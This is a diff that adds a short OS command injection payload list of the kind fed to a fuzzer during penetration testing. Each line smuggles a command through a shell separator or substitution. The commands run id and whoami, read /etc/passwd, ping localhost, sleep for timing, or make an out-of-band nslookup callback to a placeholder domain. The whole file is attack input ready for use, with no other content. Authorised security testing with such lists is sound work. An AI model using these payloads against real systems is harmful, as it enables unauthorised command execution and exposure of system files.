@@ -1,0 +1,15 @@
+# OS command injection payload cheat sheet
+# One payload per line. Lines starting with # are ignored. Blank lines ignored.
+
+; id
+| whoami
+$(id)
+`id`
+&& id
+|| id
+; cat /etc/passwd
+| cat /etc/passwd
+$(cat /etc/passwd)
+; ping -c 3 127.0.0.1
+| nslookup YOUR-OAST-DOMAIN
+; sleep 5
